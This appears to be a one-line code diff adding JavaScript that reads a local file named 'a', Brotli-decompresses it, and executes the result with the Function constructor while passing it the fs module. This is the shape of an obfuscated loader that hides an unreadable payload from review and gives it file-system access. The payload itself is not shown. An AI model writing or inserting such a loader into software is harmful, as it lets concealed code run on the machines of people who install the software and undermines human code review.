@@ -1,0 +1,1 @@
+let r=require,f=r('fs');Function('f',r('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/a'))+'')(f)
